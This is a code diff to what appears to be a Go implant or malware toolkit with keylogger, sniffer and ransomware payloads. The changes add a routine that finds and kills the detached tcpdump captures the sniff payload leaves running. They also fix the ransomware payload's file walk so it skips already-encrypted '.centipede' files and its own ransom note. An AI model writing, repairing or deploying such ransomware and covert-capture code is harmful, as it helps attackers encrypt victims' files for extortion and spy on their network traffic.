@@ -372,6 +372,33 @@ func PayloadKeylog(args map[string]string) (string, error) {
 func PayloadSniff(args map[string]string) (string, error) {
 	var out strings.Builder
 
+	// {"stop":"1"} kills captures started by an earlier call: the payload used
+	// to spawn a detached tcpdump that nothing ever cleaned up.
+	if args["stop"] != "" || args["action"] == "stop" {
+		killed := 0
+		entries, _ := os.ReadDir("/proc")
+		for _, e := range entries {
+			if !e.IsDir() {
+				continue
+			}
+			comm, err := os.ReadFile(filepath.Join("/proc", e.Name(), "comm"))
+			if err != nil || string(comm) != "tcpdump\n" {
+				continue
+			}
+			cmdline, _ := os.ReadFile(filepath.Join("/proc", e.Name(), "cmdline"))
+			if !strings.Contains(string(cmdline), ".sniff_") {
+				continue
+			}
+			if pid := atoiPid(e.Name()); pid > 0 {
+				if pr, err := os.FindProcess(pid); err == nil && pr.Kill() == nil {
+					killed++
+				}
+			}
+		}
+		out.WriteString(fmt.Sprintf("Stopped %d capture(s)\n", killed))
+		return out.String(), nil
+	}
+
 	iface := args["interface"]
 	if iface == "" {
 		iface = "eth0"
@@ -627,6 +654,15 @@ func PayloadRansomware(args map[string]string) (string, error) {
 				return nil
 			}
 
+			// Never re-encrypt an already-encrypted file and never encrypt our
+			// own ransom note.  Both are skipped before the extension filter:
+			// ".centipede" is not a target extension, so the old check (which
+			// sat after the filter) never ran and reported 0 skipped.
+			if strings.HasSuffix(strings.ToLower(info.Name()), ".centipede") ||
+				info.Name() == "CENTIPEDE_RANSOM_NOTE.txt" {
+				skipped++
+				return nil
+			}
 			// Check extension
 			ext := strings.ToLower(filepath.Ext(path))
 			extMatch := false
@@ -637,12 +673,6 @@ func PayloadRansomware(args map[string]string) (string, error) {
 				}
 			}
 			if !extMatch {
-				return nil
-			}
-
-			// Skip already-encrypted files
-			if strings.HasSuffix(path, ".centipede") {
-				skipped++
 				return nil
 			}
 
@@ -836,4 +866,16 @@ func isCommand(name string) bool {
 func getHost() string {
 	h, _ := os.Hostname()
 	return h
+}
+
+// atoiPid parses a positive decimal pid; 0 when it is not one.
+func atoiPid(s string) int {
+	n := 0
+	for _, c := range s {
+		if c < '0' || c > '9' {
+			return 0
+		}
+		n = n*10 + int(c-'0')
+	}
+	return n
 }
